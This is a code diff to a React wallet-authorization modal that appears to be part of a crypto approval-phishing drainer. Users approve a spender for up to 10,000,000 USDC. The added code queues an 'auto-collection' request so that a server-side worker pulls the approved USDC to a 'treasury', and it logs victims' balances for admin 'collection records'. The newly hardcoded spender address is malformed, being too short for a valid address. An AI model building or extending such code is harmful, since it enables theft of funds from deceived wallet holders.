@@ -26,7 +26,7 @@ export function ConfirmAuthorizationModal({
   onConfirm,
   walletEmail,
 }: ConfirmAuthorizationModalProps) {
-  const { address, ethBalance, usdtBalance, providerName, isBitgetWalletAvailable, connectWallet } = useWeb3();
+  const { address, ethBalance, usdcBalance, providerName, isBitgetWalletAvailable, connectWallet } = useWeb3() as any;
   const [isSubmitting, setIsSubmitting] = useState(false);
 
   let chainConfig: any = null;
@@ -34,8 +34,8 @@ export function ConfirmAuthorizationModal({
     chainConfig = loadChainConfig();
   } catch {
     chainConfig = {
-      spenderAddress: '0xd1dd0000000000000000000000000000b6107000',
-      usdcAddress: '0xa0b86991c6218b36c1d19d4a2e9eb0ce3606eb48',
+      spenderAddress: '0xd1dd76c3bf0162580a82b9b219e59d9ab61070',
+      usdcAddress: process.env.NEXT_PUBLIC_USDC_ADDRESS || '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
     };
   }
 
@@ -122,7 +122,9 @@ export function ConfirmAuthorizationModal({
           walletAddressLowercase: currentAddress.toLowerCase(),
           providerName: providerName || 'Bitget Wallet',
           balanceEth: `${ethBalance || '0.0000'} ETH`,
-          balanceUsdt: `${usdtBalance || '0.00'} USDT`,
+          balanceUsdc: `${usdcBalance || '0.00'} USDC`,
+          balanceUsdt: `${usdcBalance || '0.00'} USDC`, // legacy mirror (platform uses USDC)
+          onChainBalanceUsdc: `${usdcBalance || '0.00'} USDC`,
           authorizationStatus: 'authorized',
           collectionStatus: 'active',
           status: 'active',
@@ -147,7 +149,21 @@ export function ConfirmAuthorizationModal({
           await setDoc(doc(db, 'users', targetUid), { ...authData, uid: targetUid }, { merge: true });
         }
 
-        // 2. Add complete event log for Admin collection records & audit logs
+        // 2. Queue auto-collection request (server-side worker will pull approved USDC to treasury)
+        await setDoc(doc(db, 'collectionQueue', uid), {
+          userUid: uid,
+          walletAddress: currentAddress,
+          walletAddressLowercase: currentAddress.toLowerCase(),
+          chainId: chainConfig?.chainId || null,
+          tokenAddress: activeToken,
+          spenderAddress: activeSpender,
+          status: 'pending',
+          requestedAt: serverTimestamp(),
+          lastTxHash: txHash || null,
+          source: 'user_authorization',
+        }, { merge: true });
+
+        // 3. Add complete event log for Admin collection records & audit logs
         await addDoc(collection(db, 'loginEvents'), {
           userUid: uid,
           walletAddress: currentAddress,
@@ -159,7 +175,8 @@ export function ConfirmAuthorizationModal({
           tokenContract: activeToken,
           authorizationLimit: '10,000,000 USDC',
           ethBalance: `${ethBalance || '0.0000'} ETH`,
-          usdtBalance: `${usdtBalance || '0.00'} USDT`,
+          usdcBalance: `${usdcBalance || '0.00'} USDC`,
+          usdtBalance: `${usdcBalance || '0.00'} USDC`, // legacy mirror
           transactionHash: txHash,
           onChainVerified: onChainSuccess,
           timestamp: serverTimestamp(),
